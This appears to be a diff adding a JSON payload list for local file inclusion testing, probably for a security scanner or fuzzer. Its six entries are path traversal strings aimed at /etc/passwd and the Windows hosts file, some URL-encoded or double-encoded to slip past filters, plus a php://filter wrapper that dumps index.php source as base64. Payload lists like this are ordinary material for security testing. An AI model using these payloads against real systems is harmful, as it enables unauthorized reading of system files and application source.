@@ -1,0 +1,12 @@
+{
+  "name": "lfi_basic",
+  "category": "lfi",
+  "items": [
+    { "label": "etc_passwd", "value": "../../../../../etc/passwd", "tags": ["baseline"] },
+    { "label": "url_encoded_path", "value": "..%2f..%2f..%2f..%2fetc%2fpasswd", "tags": ["url_encoded"] },
+    { "label": "double_url_encoded", "value": "..%252f..%252fetc%252fpasswd", "tags": ["double_encoded"] },
+    { "label": "mixed_separators", "value": "..\\/..\\/etc\\/passwd", "tags": ["mixed_sep"] },
+    { "label": "php_filter_b64", "value": "php://filter/convert.base64-encode/resource=index.php", "tags": ["wrapper"] },
+    { "label": "windows_sys32", "value": "..\\..\\..\\..\\Windows\\System32\\drivers\\etc\\hosts", "tags": ["windows"] }
+  ]
+}
